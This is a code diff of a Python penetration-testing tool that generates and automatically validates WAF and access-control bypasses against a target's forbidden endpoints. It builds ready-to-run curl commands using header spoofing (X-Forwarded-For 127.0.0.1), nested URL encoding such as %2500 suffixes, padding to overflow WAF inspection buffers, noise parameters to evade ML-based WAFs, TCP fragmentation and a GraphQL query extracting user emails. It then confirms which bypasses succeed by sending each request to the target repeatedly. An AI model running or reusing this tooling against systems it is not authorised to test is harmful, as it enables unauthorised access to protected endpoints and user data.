+            bypass_types.TCP_FRAGMENTATION: self._generate_tcp_fragmentation_bypass,
+            bypass_types.ML_WAF_EVASION: self._generate_ml_evasion_bypass,
+            bypass_types.GRAPHQL_REST: self._generate_graphql_rest_bypass,
+        }
+
+    def _generate_generic_bypass(self, discrepancy: Dict):
+        """Build a minimal bypass entry for a CONFIRMED discrepancy whose type has
+        no dedicated generator, so it is never silently dropped (finding D2)."""
+        url = (discrepancy.get('forbidden_url') or discrepancy.get('test_url')
+               or self.forbidden_endpoint)
+        method = discrepancy.get('method', 'GET')
+        headers = discrepancy.get('headers') or {}
+        label = discrepancy.get('type', 'Unknown')
+        bypass = {
+            'id': f"bypass_{len(self.bypasses) + 1}",
+            'type': label,
+            'discrepancy': discrepancy,
+            'severity': discrepancy.get('severity', 'MEDIUM'),
+            'method': method,
+            'url': url,
+            'headers': headers,
+            'description': f"Confirmed discrepancy bypass: {discrepancy.get('test_name', label)}",
+            'curl_command': self._generate_curl(url, method, headers),
+            'causal_trace': self._make_causal_trace(discrepancy),
+        }
+        if not self._is_semantic_duplicate(bypass):
+            self.bypasses.append(bypass)
     
+    # ------------------------------------------------------------------
+    # Deduplicazione semantica — TASK 2.5
+    # ------------------------------------------------------------------
+
+    @staticmethod
+    def _canonicalize_path_transform(url: str) -> str:
+        """
+        Classifica la categoria di trasformazione applicata al path,
+        non il path risultante — per deduplicazione semantica.
+        """
+        path = urllib.parse.urlparse(url).path.lower()
+        if re.search(r'%[0-9a-f]{2}', path):
+            return 'encoding'
+        if '\u2215' in path or '\u29f8' in path or '%e2%80%8b' in path.lower():
+            return 'unicode'
+        if re.search(r'/\./|/\.\.$|/\.\.|\./', path):
+            return 'dot_segment'
+        if re.search(r'/[a-z]+[A-Z]|/[A-Z][a-z]', urllib.parse.urlparse(url).path):
+            return 'case'
+        if path.endswith('/') or path.endswith('/.') or path.endswith('/..'):
+            return 'trailing'
+        return 'other'
+
+    def _is_semantic_duplicate(self, bypass: dict) -> bool:
+        """
+        Ritorna True se un bypass semanticamente equivalente è già stato
+        aggiunto. Tra duplicati sopravvive quello con severity più alta
+        (gestito dal chiamante: non appendere se già presente).
+        """
+        btype = bypass.get('type', '')
+
+        if btype in ('Header Confusion', 'Advanced Statistical Bypass'):
+            key = (btype,
+                   frozenset(bypass.get('headers', {}).keys()),
+                   bypass.get('method', 'GET'))
+        elif btype in ('Path Normalization', 'Semantic Evolutionary Bypass',
+                       'Encoding Confusion'):
+            url = bypass.get('url', bypass.get('test_url', ''))
+            key = (btype, self._canonicalize_path_transform(url))
+        elif btype == 'Method Confusion':
+            key = (btype, bypass.get('method', ''))
+        elif btype == 'Nested Encoding':
+            # Due suffix che usano la stessa tecnica base (es. %2500.md e %2500.pdf)
+            # sono semanticamente identici: stessa trasformazione, estensione diversa.
+            # La chiave canonicalizza al pattern di tecnica ignorando l'estensione finale.
+            suffix = bypass.get('discrepancy', {}).get('encoded_path',
+                     bypass.get('discrepancy', {}).get('variant', ''))
+            # Estrai solo la parte di trasformazione prima del punto (es. '%2500' da '%2500.md')
+            technique = suffix.split('.')[0] if suffix else suffix
+            key = (btype, technique)
+        else:
+            key = (btype,
+                   str(bypass.get('headers', {})),
+                   bypass.get('url', ''))
+
+        if key in self._bypass_semantic_keys:
+            return True
+        self._bypass_semantic_keys.add(key)
+        return False
+
+    # ------------------------------------------------------------------
+    # Causal trace — TASK 2.6
+    # ------------------------------------------------------------------
+
+    _LAYER_BY_TYPE = {
+        'Header Confusion': 'WAF/CDN',
+        'Advanced Statistical Bypass': 'WAF/CDN',
+        'Path Normalization': 'WAF/Proxy',
+        'Semantic Evolutionary Bypass': 'WAF/Proxy',
+        'Encoding Confusion': 'WAF/CDN',
+        'Method Confusion': 'WAF',
+        'Protocol Confusion': 'CDN/Proxy',
+        'Anchor Tag Mutation': 'WAF/Application',
+        'Graph Optimized Bypass': 'WAF/CDN',
+    }
+
+    def _identify_bypassed_layer(self, discrepancy: dict) -> str:
+        """
+        Determina il layer aggirato dal tipo di discrepancy.
+        Fallback: cerca nel stack_info se disponibile.
+        """
+        btype = discrepancy.get('type', '')
+        return self._LAYER_BY_TYPE.get(btype, 'Unknown')
+
+    def _make_causal_trace(self, discrepancy: dict) -> dict:
+        """Popola il causal_trace da propagare nel bypass dict."""
+        return {
+            'layer_bypassed': self._identify_bypassed_layer(discrepancy),
+            'primary_evidence': discrepancy.get('evidence', ''),
+            'discrepancy_type': discrepancy.get('type', ''),
+            'bayesian_probability': discrepancy.get('bayesian_probability'),
+            'source': discrepancy.get('source', 'classic'),
+        }
+
     def _generate_header_bypass(self, discrepancy: Dict):
         """Generate header-based bypass"""
+        url = discrepancy.get('forbidden_url') or self.forbidden_endpoint
+        headers = discrepancy.get('headers') or {}
+        test_name = discrepancy.get('test_name', 'unknown')
         bypass = {
             'id': f"bypass_{len(self.bypasses) + 1}",
             'type': 'Header Confusion',
             'discrepancy': discrepancy,
             'severity': discrepancy.get('severity', 'MEDIUM'),
             'method': 'GET',
-            'url': discrepancy['forbidden_url'],
-            'headers': discrepancy['headers'],
-            'description': f"Header confusion bypass: {discrepancy['test_name']}",
-            'curl_command': self._generate_curl(discrepancy['forbidden_url'], 'GET', discrepancy['headers'])
+            'url': url,
+            'headers': headers,
+            'description': f"Header confusion bypass: {test_name}",
+            'curl_command': self._generate_curl(url, 'GET', headers),
+            'causal_trace': self._make_causal_trace(discrepancy),
         }
-        self.bypasses.append(bypass)
+        if not self._is_semantic_duplicate(bypass):
+            self.bypasses.append(bypass)
 
     def _generate_method_bypass(self, discrepancy: Dict):
         """Generate method-based bypass"""
+        method = discrepancy.get('method', 'GET')
+        url = discrepancy.get('forbidden_url') or self.forbidden_endpoint
         bypass = {
             'id': f"bypass_{len(self.bypasses) + 1}",
             'type': 'Method Confusion',
             'discrepancy': discrepancy,
             'severity': discrepancy.get('severity', 'MEDIUM'),
-            'method': discrepancy['method'],
-            'url': discrepancy['forbidden_url'],
+            'method': method,
+            'url': url,
             'headers': {},
-            'description': f"HTTP method bypass using {discrepancy['method']}",
-            'curl_command': self._generate_curl(discrepancy['forbidden_url'], discrepancy['method'], {})
+            'description': f"HTTP method bypass using {method}",
+            'curl_command': self._generate_curl(url, method, {}),
+            'causal_trace': self._make_causal_trace(discrepancy),
         }
-        self.bypasses.append(bypass)
+        if not self._is_semantic_duplicate(bypass):
+            self.bypasses.append(bypass)
 
     def _generate_path_bypass(self, discrepancy: Dict):
         """Generate path-based bypass"""
@@ -4852,9 +7647,11 @@ class BypassGenerator:
             'url': discrepancy['test_url'],
             'headers': {},
             'description': f"Path normalization bypass: {discrepancy['variant']}",
-            'curl_command': self._generate_curl(discrepancy['test_url'], 'GET', {})
+            'curl_command': self._generate_curl(discrepancy['test_url'], 'GET', {}),
+            'causal_trace': self._make_causal_trace(discrepancy),
         }
-        self.bypasses.append(bypass)
+        if not self._is_semantic_duplicate(bypass):
+            self.bypasses.append(bypass)
 
     def _generate_protocol_bypass(self, discrepancy: Dict):
         """Generate protocol-based bypass"""
@@ -4867,9 +7664,11 @@ class BypassGenerator:
             'url': discrepancy['forbidden_url'],
             'headers': {},
             'description': f"Protocol confusion bypass: {discrepancy['test']}",
-            'curl_command': f"# Use HTTP/1.0: curl --http1.0 '{discrepancy['forbidden_url']}'"
+            'curl_command': f"# Use HTTP/1.0: curl --http1.0 '{discrepancy['forbidden_url']}'",
+            'causal_trace': self._make_causal_trace(discrepancy),
         }
-        self.bypasses.append(bypass)
+        if not self._is_semantic_duplicate(bypass):
+            self.bypasses.append(bypass)
 
     def _generate_encoding_bypass(self, discrepancy: Dict):
         """Generate encoding-based bypass"""
@@ -4882,10 +7681,278 @@ class BypassGenerator:
             'url': discrepancy['test_url'],
             'headers': {},
             'description': f"Encoding confusion bypass: {discrepancy['encoded_variant']}",
-            'curl_command': self._generate_curl(discrepancy['test_url'], 'GET', {})
+            'curl_command': self._generate_curl(discrepancy['test_url'], 'GET', {}),
+            'causal_trace': self._make_causal_trace(discrepancy),
         }
-        self.bypasses.append(bypass)
-    
+        if not self._is_semantic_duplicate(bypass):
+            self.bypasses.append(bypass)
+
+    def _generate_nested_encoding_bypass(self, discrepancy: Dict):
+        """Generate bypass from Nested Encoding / Extension Suffix discrepancy.
+
+        Handles two source patterns:
+        - Extension Suffix Bypass: discrepancy['test_url'] is the full URL
+          (e.g. https://target/ftp/eastere.gg%2500.md)
+        - Path-relative encoding: discrepancy['encoded_path'] is a relative path
+          appended to forbidden_endpoint (e.g. /%2561dmin)
+        """
+        test_url = discrepancy.get('test_url', '')
+        suffix   = discrepancy.get('encoded_path', discrepancy.get('variant', ''))
+
+        # Fallback: reconstruct URL from forbidden_endpoint + encoded_path
+        if not test_url and suffix:
+            base = discrepancy.get('forbidden_url', self.forbidden_endpoint)
+            test_url = f"{base}{suffix}"
+
+        if not test_url:
+            return
+        bypass = {
+            'id':           f"bypass_{len(self.bypasses) + 1}",
+            'type':         'Nested Encoding',
+            'discrepancy':  discrepancy,
+            'severity':     discrepancy.get('severity', 'HIGH'),
+            'method':       'GET',
+            'url':          test_url,
+            'headers':      {},
+            'description':  f"Extension suffix encoding bypass: {suffix!r}",
+            'curl_command': self._generate_curl(test_url, 'GET', {}),
+            'causal_trace': self._make_causal_trace(discrepancy),
+        }
+        if not self._is_semantic_duplicate(bypass):
+            self.bypasses.append(bypass)
+
+    def _generate_anchor_tag_bypass(self, discrepancy: Dict):
+        """Generate anchor tag mutation bypass (only called for confirmed bypasses)."""
+        import urllib.parse as _up
+        import shlex as _shlex
+        method = discrepancy.get('method', 'POST')
+        url = discrepancy.get('forbidden_url', '')
+        payload = discrepancy.get('payload', '')
+        mp = discrepancy.get('mutation_point', '')
+
+        if method == 'GET':
+            bypass_url = url  # already contains ?q=... from tester
+            curl_cmd = f"curl -i {_shlex.quote(bypass_url)}"
+            curl_data = {'method': 'GET', 'path': _up.urlparse(bypass_url).path,
+                         'query': _up.urlparse(bypass_url).query}
+        else:
+            bypass_url = url
+            encoded = _up.urlencode({'input': payload, 'q': payload})
+            curl_cmd = (f"curl -i -X POST "
+                        f"-H 'Content-Type: application/x-www-form-urlencoded' "
+                        f"-d {_shlex.quote(encoded)} {_shlex.quote(bypass_url)}")
+            curl_data = {'method': 'POST', 'data': encoded,
+                         'headers': {'Content-Type': 'application/x-www-form-urlencoded'}}
+
+        bypass = {
+            'id': f"bypass_{len(self.bypasses) + 1}",
+            'type': 'Anchor Tag Mutation',
+            'discrepancy': discrepancy,
+            'severity': discrepancy.get('severity', 'CRITICAL'),
+            'method': method,
+            'url': bypass_url,
+            'headers': curl_data.get('headers', {}),
+            'payload': payload,
+            'description': (f"WAF bypass via <a> tag mutation [{mp}]: "
+                            f"{discrepancy.get('description', '')}"),
+            'curl_command': curl_cmd,
+            'curl_data': curl_data,
+            'causal_trace': self._make_causal_trace(discrepancy),
+        }
+        if not self._is_semantic_duplicate(bypass):
+            self.bypasses.append(bypass)
+
+    def _generate_advanced_statistical_bypass(self, discrepancy: Dict):
+        """Generate bypass from Advanced Statistical discrepancy."""
+        url = discrepancy.get('url', discrepancy.get('forbidden_url', ''))
+        headers = discrepancy.get('headers', {})
+        bypass = {
+            'id': f"bypass_{len(self.bypasses) + 1}",
+            'type': 'Advanced Statistical Bypass',
+            'discrepancy': discrepancy,
+            'severity': discrepancy.get('severity', 'HIGH'),
+            'method': discrepancy.get('method', 'GET'),
+            'url': url,
+            'headers': headers,
+            'source': 'advanced',
+            'description': (
+                f"Advanced statistical bypass: {discrepancy.get('evidence', '')}"
+            ),
+            'curl_command': self._generate_curl(
+                url, discrepancy.get('method', 'GET'), headers
+            ),
+            'causal_trace': self._make_causal_trace(discrepancy),
+        }
+        if not self._is_semantic_duplicate(bypass):
+            self.bypasses.append(bypass)
+
+    def _generate_semantic_evolutionary_bypass(self, discrepancy: Dict):
+        """Generate bypass from Semantic Evolutionary discrepancy."""
+        forbidden_url = discrepancy.get('forbidden_url', '')
+        evolved_payload = discrepancy.get('evolved_payload', '')
+        url = discrepancy.get('url', forbidden_url)
+        bypass = {
+            'id': f"bypass_{len(self.bypasses) + 1}",
+            'type': 'Semantic Evolutionary Bypass',
+            'discrepancy': discrepancy,
+            'severity': discrepancy.get('severity', 'HIGH'),
+            'method': 'GET',
+            'url': url,
+            'headers': {},
+            'payload': evolved_payload,
+            'source': 'advanced',
+            'description': (
+                f"Semantic evolutionary bypass via {discrepancy.get('mutation_operator', 'mutation')}: "
+                f"{evolved_payload[:60]}"
+            ),
+            'curl_command': self._generate_curl(url, 'GET', {}),
+            'causal_trace': self._make_causal_trace(discrepancy),
+        }
+        if not self._is_semantic_duplicate(bypass):
+            self.bypasses.append(bypass)
+
+    def _generate_graph_optimized_bypass(self, discrepancy: Dict):
+        """Generate bypass from Graph Optimized A* attack chain."""
+        url = discrepancy.get('url', discrepancy.get('forbidden_url', ''))
+        headers = discrepancy.get('headers', {})
+        bypass = {
+            'id': f"bypass_{len(self.bypasses) + 1}",
+            'type': 'Graph Optimized Bypass',
+            'discrepancy': discrepancy,
+            'severity': discrepancy.get('severity', 'HIGH'),
+            'method': discrepancy.get('method', 'GET'),
+            'url': url,
+            'headers': headers,
+            'source': 'advanced',
+            'description': (
+                f"Graph A* optimized bypass — technique: {discrepancy.get('technique', 'unknown')}"
+            ),
+            'curl_command': self._generate_curl(
+                url, discrepancy.get('method', 'GET'), headers
+            ),
+            'causal_trace': self._make_causal_trace(discrepancy),
+        }
+        if not self._is_semantic_duplicate(bypass):
+            self.bypasses.append(bypass)
+
+    def _generate_buffer_boundary_bypass(self, discrepancy: Dict):
+        """Generate bypasses from Buffer Boundary discrepancy (large URL accepted by backend)."""
+        forbidden_url = discrepancy.get('forbidden_url', discrepancy.get('url', ''))
+        if not forbidden_url:
+            return
+        # Try path padding to push past WAF inspection limits
+        parsed = urllib.parse.urlparse(forbidden_url)
+        path = parsed.path
+        for padding_size in [256, 512, 2048]:
+            padding = 'A' * padding_size
+            padded_url = f"{parsed.scheme}://{parsed.netloc}{path}?padding={padding}"
+            bypass = {
+                'id': f"bypass_{len(self.bypasses) + 1}",
+                'type': 'Buffer Boundary',
+                'discrepancy': discrepancy,
+                'severity': 'MEDIUM',
+                'method': 'GET',
+                'url': padded_url,
+                'headers': {},
+                'source': 'buffer_boundary',
+                'description': f"Buffer boundary bypass — URL padded to overflow WAF inspection buffer ({padding_size} bytes padding)",
+                'curl_command': self._generate_curl(padded_url, 'GET', {}),
+                'causal_trace': self._make_causal_trace(discrepancy),
+            }
+            if not self._is_semantic_duplicate(bypass):
+                self.bypasses.append(bypass)
+
+    def _generate_tcp_fragmentation_bypass(self, discrepancy: Dict):
+        """Generate bypass suggestion for TCP fragmentation (requires network-level tool)."""
+        payload = discrepancy.get('payload', {})
+        forbidden_url = discrepancy.get('forbidden_url', discrepancy.get('url', ''))
+        if not forbidden_url:
+            return
+        bypass = {
+            'id': f"bypass_{len(self.bypasses) + 1}",
+            'type': 'TCP Fragmentation',
+            'discrepancy': discrepancy,
+            'severity': 'HIGH',
+            'method': 'GET',
+            'url': forbidden_url,
+            'headers': {},
+            'source': 'tcp_fragmentation',
+            'description': (
+                "TCP fragmentation bypass — split HTTP request across TCP segments to evade "
+                "WAF deep-packet inspection. Requires low-level socket or scapy."
+            ),
+            'manual_payload': payload,
+            'curl_command': f"# TCP fragmentation requires raw socket — use scapy or fragrouter\n"
+                            f"# Target: {forbidden_url}\n"
+                            f"# Part 1: {payload.get('part1', 'GET /adm')}\n"
+                            f"# Part 2: {payload.get('part2', 'in HTTP/1.1...')}",
+            'causal_trace': self._make_causal_trace(discrepancy),
+        }
+        if not self._is_semantic_duplicate(bypass):
+            self.bypasses.append(bypass)
+
+    def _generate_ml_evasion_bypass(self, discrepancy: Dict):
+        """Generate bypass from ML WAF Evasion discrepancy (context window overflow)."""
+        forbidden_url = discrepancy.get('forbidden_url', discrepancy.get('url', ''))
+        if not forbidden_url:
+            return
+        parsed = urllib.parse.urlparse(forbidden_url)
+        path = parsed.path
+        # Technique: inflate the request with irrelevant tokens to exceed ML model context window
+        noise = 'a=1&' * 200  # large query string of meaningless params
+        evasion_url = f"{parsed.scheme}://{parsed.netloc}{path}?{noise}"
+        bypass = {
+            'id': f"bypass_{len(self.bypasses) + 1}",
+            'type': 'ML WAF Evasion',
+            'discrepancy': discrepancy,
+            'severity': 'HIGH',
+            'method': 'GET',
+            'url': evasion_url,
+            'headers': {'X-Forwarded-For': '127.0.0.1', 'X-Real-IP': '127.0.0.1'},
+            'source': 'ml_evasion',
+            'description': (
+                "ML WAF evasion — context window overflow: inflate request with 200+ "
+                "noise parameters to push the actual attack token past the model's inspection window"
+            ),
+            'curl_command': self._generate_curl(
+                evasion_url, 'GET', {'X-Forwarded-For': '127.0.0.1'}
+            ),
+            'causal_trace': self._make_causal_trace(discrepancy),
+        }
+        if not self._is_semantic_duplicate(bypass):
+            self.bypasses.append(bypass)
+
+    def _generate_graphql_rest_bypass(self, discrepancy: Dict):
+        """Generate bypass from GraphQL batch query accepted on REST endpoint."""
+        forbidden_url = discrepancy.get('forbidden_url', discrepancy.get('url', ''))
+        if not forbidden_url:
+            return
+        parsed = urllib.parse.urlparse(forbidden_url)
+        path = parsed.path
+        graphql_url = f"{parsed.scheme}://{parsed.netloc}/graphql"
+        bypass = {
+            'id': f"bypass_{len(self.bypasses) + 1}",
+            'type': 'GraphQL-REST Confusion',
+            'discrepancy': discrepancy,
+            'severity': 'MEDIUM',
+            'method': 'POST',
+            'url': graphql_url,
+            'headers': {'Content-Type': 'application/json'},
+            'source': 'graphql_rest_confusion',
+            'description': (
+                f"GraphQL-REST gateway confusion — REST endpoint '{path}' also "
+                "accessible via GraphQL batching. WAF may not inspect GraphQL POST body."
+            ),
+            'body': f'{{"query":"{{ users {{ id email }} }}"}}',
+            'curl_command': (
+                f"curl -i -X POST -H 'Content-Type: application/json' "
+                f"-d '{{\"query\":\"{{ users {{ id email }} }}\"}}' '{graphql_url}'"
+            ),
+            'causal_trace': self._make_causal_trace(discrepancy),
+        }
+        if not self._is_semantic_duplicate(bypass):
+            self.bypasses.append(bypass)
+
     def _generate_curl(self, url: str, method: str, headers: Dict) -> str:
         """Generate curl command"""
         cmd = ['curl', '-i']
@@ -5030,15 +8097,36 @@ class BypassGenerator:
         return chains
 
 
+_SOFT_BLOCK_PATTERNS = [
+    'just a moment',
+    'please verify you are human',
+    'checking your browser',
+    'ddos protection by',
+    'enable javascript and cookies',
+    'ray id',
+    'cf-mitigated',
+    'captcha',
+    'are you a robot',
+    'access denied',
+    'security check',
+    'attention required',
+    'please wait',
+    'bot protection',
+]
+
+
 class BypassValidator:
     """
     Validates generated bypasses to confirm they work.
     """
-    
+
     def __init__(self, bypasses: List[Dict], session: requests.Session):
         self.bypasses = bypasses
         self.session = session
         self.validated = []
+        # Iniettati opzionalmente dal chiamante per logging nel DB
+        self.learning_db = None
+        self.scan_id = None
     
     def validate_all(self):
         """Validate all generated bypasses"""
@@ -5061,32 +8149,123 @@ class BypassValidator:
         print(f"\n  📊 Validation complete: {len(self.validated)}/{len(self.bypasses)} bypasses confirmed")
         return self.validated
     
-    def _validate_bypass(self, bypass: Dict) -> bool:
-        """Validate a single bypass"""
+    @staticmethod
+    def _is_soft_blocked(response) -> bool:
+        """
+        Rileva soft-block WAF: risposta 200 con body challenge (Cloudflare JS,
+        CAPTCHA, redirect /cdn-cgi/challenge, ecc.).
+        Questi falsi 2xx vanno filtrati prima della conferma bypass.
+        """
+        # Controlla header Location per redirect challenge (allow_redirects=False)
+        location = response.headers.get('Location', '')
+        if '/cdn-cgi/challenge' in location or '/cdn-cgi/l/chk_jschl' in location:
+            return True
+        # Controlla header Cloudflare mitigation
+        if response.headers.get('cf-mitigated', '').lower() == 'challenge':
+            return True
+        # Controlla body per pattern challenge
         try:
-            response = self.session.request(
-                method=bypass['method'],
-                url=bypass['url'],
-                headers=bypass.get('headers', {}),
-                timeout=10
-            )
-            
-            # Success if we get anything other than 403/401
-            if response.status_code not in [403, 401]:
-                bypass['validation'] = {
-                    'status': 'CONFIRMED',
-                    'response_code': response.status_code,
-                    'validated_at': datetime.now().isoformat()
-                }
-                return True
-            
+            body_lower = response.text[:4000].lower()
+        except Exception:
             return False
-        except Exception as e:
+        return any(pattern in body_lower for pattern in _SOFT_BLOCK_PATTERNS)
+
+    def _validate_bypass(self, bypass: Dict) -> bool:
+        """Validate a single bypass con N=3 run e soft-block detection.
+
+        Un bypass è confermato solo se ≥ 2 run su 3 restituiscono 2xx
+        E non presentano soft-block (challenge WAF mimetizzato come 200).
+        Delay randomizzato tra run per ridurre hit su cache deterministico.
+        """
+        _2XX = {200, 201, 202, 203, 204, 205, 206}
+        n_runs = 3
+        run_results = []
+        confirmed_runs = 0
+
+        # Path Normalization bypasses usano redirect (es. /../ → 301 → parent/):
+        # allow_redirects=True per catturare il 200 finale invece del 301 intermedio.
+        follow_redirects = bypass.get('type') == 'Path Normalization'
+
+        for run_idx in range(1, n_runs + 1):
+            # Delay randomizzato inter-run (primo run senza delay)
+            if run_idx > 1:
+                time.sleep(random.uniform(0.5, 2.0))
+            try:
+                response = self.session.request(
+                    method=bypass['method'],
+                    url=bypass['url'],
+                    headers=bypass.get('headers', {}),
+                    timeout=10,
+                    allow_redirects=follow_redirects
+                )
+                sc = response.status_code
+                soft_blocked = self._is_soft_blocked(response)
+                run_ok = sc in _2XX and not soft_blocked
+
+                # Log soft-block nel DB se rilevato
+                if soft_blocked and self.learning_db and self.scan_id:
+                    self.learning_db.record_evidence_weight(
+                        scan_id=self.scan_id,
+                        evidence_type='soft_block.detected',
+                        tool='traceroute',
+                        lr=0.0,
+                        true_positive=False
+                    )
+
+                run_results.append({
+                    'run': run_idx,
+                    'status': sc,
+                    'soft_blocked': soft_blocked,
+                    'confirmed': run_ok
+                })
+                if run_ok:
+                    confirmed_runs += 1
+
+            except Exception as e:
+                run_results.append({
+                    'run': run_idx,
+                    'status': 0,
+                    'soft_blocked': False,
+                    'confirmed': False,
+                    'error': str(e)
+                })
+
+        success_rate = confirmed_runs / n_runs
+
+        if confirmed_runs >= 2:
             bypass['validation'] = {
-                'status': 'ERROR',
-                'error': str(e)
+                'status': 'CONFIRMED',
+                'response_code': next(
+                    (r['status'] for r in run_results if r.get('confirmed')), 200
+                ),
+                'run_results': run_results,
+                'success_rate': success_rate,
+                'validated_at': datetime.now().isoformat()
             }
-            return False
+            return True
+
+        # Almeno un run con status insolito (non blocco standard) → DISCREPANCY
+        unusual = any(
+            r['status'] not in {0, 400, 401, 403, 421, 429, 503}
+            and r['status'] != 0
+            for r in run_results
+        )
+        if unusual:
+            best_code = next(
+                (r['status'] for r in run_results
+                 if r['status'] not in {0, 400, 401, 403, 421, 429, 503}),
+                run_results[0]['status']
+            )
+            bypass['validation'] = {
+                'status': 'DISCREPANCY',
+                'response_code': best_code,
+                'run_results': run_results,
+                'success_rate': success_rate,
+                'validated_at': datetime.now().isoformat(),
+                'note': f'Response differs but not confirmed bypass (success_rate={success_rate:.0%})'
+            }
+
+        return False
 
 
 class ReportGenerator:
@@ -5105,7 +8284,7 @@ class ReportGenerator:
         """Generate human-readable text report"""
         report = f"""
 {'=' * 80}
-APPLICATION STACK TRACEROUTE v3.5.5 - INTELLIGENT RECONSTRUCTION
+APPLICATION STACK TRACEROUTE v{__version__} - INTELLIGENT RECONSTRUCTION
 {'=' * 80}
 
 🎯 TARGET: {self.target_url}
@@ -5142,24 +8321,42 @@ APPLICATION STACK TRACEROUTE v3.5.5 - INTELLIGENT RECONSTRUCTION
         else:
             report += "  ✅ No discrepancies found - stack is consistent\n\n"
 
-        # Bypasses
+        # Bypasses — break down by validation status so DISCREPANCY and
+        # UNCONFIRMED candidates are visible, not just CONFIRMED ones (R3).
+        def _status(b):
+            return b.get('validation', {}).get('status', 'UNCONFIRMED')
+        n_confirmed = sum(1 for b in self.bypasses if _status(b) == 'CONFIRMED')
+        n_discrepancy = sum(1 for b in self.bypasses if _status(b) == 'DISCREPANCY')
+        n_unconfirmed = len(self.bypasses) - n_confirmed - n_discrepancy
+
         report += f"\n{'=' * 80}\n"
         report += f"🛠️ GENERATED BYPASSES: {len(self.bypasses)}\n"
+        report += (f"   CONFIRMED: {n_confirmed}, DISCREPANCY: {n_discrepancy}, "
+                   f"UNCONFIRMED: {n_unconfirmed}\n")
         report += f"{'=' * 80}\n\n"
 
         if self.bypasses:
             for idx, bypass in enumerate(self.bypasses, 1):
                 report += f"  {idx}. {bypass['type']}\n"
                 report += f"     ID: {bypass['id']}\n"
+                report += f"     Status: {_status(bypass)}\n"
                 severity = bypass.get('severity', 'MEDIUM')
                 report += f"     Severity: {severity}\n"
                 report += f"     Description: {bypass['description']}\n"
                 report += f"     Command: {bypass['curl_command']}\n"
-                
+
+                ct = bypass.get('causal_trace')
+                if ct:
+                    report += f"     Layer aggirato: {ct.get('layer_bypassed', 'N/A')}\n"
+                    if ct.get('primary_evidence'):
+                        report += f"     Evidenza: {ct['primary_evidence']}\n"
+                    if ct.get('bayesian_probability') is not None:
+                        report += f"     Probabilità bayesiana: {ct['bayesian_probability']:.1%}\n"
+
                 if 'validation' in bypass:
                     status = bypass['validation']['status']
                     report += f"     Validation: {status}\n"
-                
+
                 report += "\n"
         else:
             report += "  ⚠️ No bypasses generated\n\n"
@@ -5181,17 +8378,17 @@ APPLICATION STACK TRACEROUTE v3.5.5 - INTELLIGENT RECONSTRUCTION
         Saves to organized directory structure:
         results/{domain}_{timestamp}/bypasses_{domain}_{timestamp}.json
         """
-        # Generate domain and timestamp
+        # Reuse the directory created at init time (shared with debug log).
+        # Fall back to creating a new one only if called standalone.
         domain = urlparse(self.target_url).netloc.replace(':', '_').replace('.', '_')
-        timestamp = int(time.time())
-
-        # Create organized directory structure
-        results_base = "results"
-        scan_dir = f"{domain}_{timestamp}"
-        output_dir = os.path.join(results_base, scan_dir)
-
-        # Create directory if it doesn't exist
-        os.makedirs(output_dir, exist_ok=True)
+        if hasattr(self, 'results_dir') and os.path.isdir(self.results_dir):
+            output_dir = self.results_dir
+            timestamp = self._scan_ts
+        else:
+            timestamp = int(time.time())
+            ensure_results_base()
+            output_dir = os.path.join(RESULTS_BASE_STR, f"{domain}_{timestamp}")
+            os.makedirs(output_dir, exist_ok=True)
 
         # Generate filename if not provided
         if not filename:
@@ -5223,12 +8420,18 @@ APPLICATION STACK TRACEROUTE v3.5.5 - INTELLIGENT RECONSTRUCTION
                 'description': bypass.get('description', ''),
                 'validated': bypass.get('validation', {}).get('status') == 'CONFIRMED',
                 'curl_data': bypass.get('curl_data', {}),
-                'payload': str(bypass.get('payload', ''))
+                'payload': str(bypass.get('payload', '')),
+                'method': bypass.get('method', 'GET'),
             }
 
-            # Generate curl command (v2.8 style)
-            curl_command = self._generate_curl_command(bypass_entry)
-            bypass_entry['curl_command'] = curl_command
+            # Preserva il curl_command già calcolato dai generator (_generate_method_bypass,
+            # _generate_path_bypass, ecc.) che includono il metodo HTTP corretto.
+            # Ricalcola solo se assente (backward compat con bypass da engine esterno).
+            existing_curl = bypass.get('curl_command', '')
+            if existing_curl and not existing_curl.startswith('curl -i \'\''):
+                bypass_entry['curl_command'] = existing_curl
+            else:
+                bypass_entry['curl_command'] = self._generate_curl_command(bypass_entry)
 
             export_data['bypasses'].append(bypass_entry)
 
@@ -5249,8 +8452,12 @@ APPLICATION STACK TRACEROUTE v3.5.5 - INTELLIGENT RECONSTRUCTION
         curl_data = bypass_entry.get('curl_data', {})
 
         if not curl_data:
-            # Fallback: simple command based on bypass type
-            return f"curl -i '{bypass_entry.get('target', base_url)}'"
+            # Fallback: usa il method dal bypass_entry se disponibile
+            method = bypass_entry.get('method', 'GET')
+            url = bypass_entry.get('target', base_url)
+            if method and method != 'GET':
+                return f"curl -i -X {method} '{url}'"
+            return f"curl -i '{url}'"
 
         method = curl_data.get('method', 'GET')
 
@@ -5288,39 +8495,91 @@ APPLICATION STACK TRACEROUTE v3.5.5 - INTELLIGENT RECONSTRUCTION
         return ' '.join(cmd_parts)
 
 
+def _normalize_target_url(raw: str) -> str:
+    """Normalise and validate a target URL. Fixes a single-slash scheme
+    (``https:/host`` -> ``https://host``), adds a missing scheme, and rejects a
+    URL with no host with a clear error instead of a later crash."""
+    url = (raw or '').strip()
+    # Repair a scheme written with 0 or 1 slash (https:host / https:/host) without
+    # touching a correct 'https://host'.
+    url = re.sub(r'^(https?):/?(?!/)', r'\1://', url, flags=re.IGNORECASE)
+    if not re.match(r'^[a-zA-Z][a-zA-Z0-9+.\-]*://', url):
+        url = 'https://' + url
+    parsed = urlparse(url)
+    if not parsed.netloc:
+        raise ValueError(f"Invalid target URL: {raw!r} (no host supplied)")
+    return url
+
+
 class ApplicationTraceroute:
     """
     Main orchestrator for the complete analysis workflow.
     """
     
-    def __init__(self, target_url: str, forbidden_endpoint: Optional[str] = None, 
-                 skip_forbidden_tests: bool = False):
+    def __init__(self, target_url: str, forbidden_endpoint: Optional[str] = None,
+                 skip_forbidden_tests: bool = False, debug_mode: bool = False,
+                 enable_ssrf: bool = False):
+        target_url = _normalize_target_url(target_url)
         self.target_url = target_url.rstrip('/')
+        self.enable_ssrf = enable_ssrf
         self.forbidden_endpoint = forbidden_endpoint
         self.skip_forbidden_tests = skip_forbidden_tests
-        
-        # Initialize session
-        self.session = requests.Session()
-        self.session.verify = False
-        
+
+        # Create a single results directory shared by JSON export and debug log.
+        # Use the same domain slug and timestamp as export_json() so everything
+        # lands in one folder regardless of when each piece is written.
+        ensure_results_base()
+        domain = urlparse(self.target_url).netloc.replace(':', '_').replace('.', '_')
+        self._scan_ts = int(time.time())
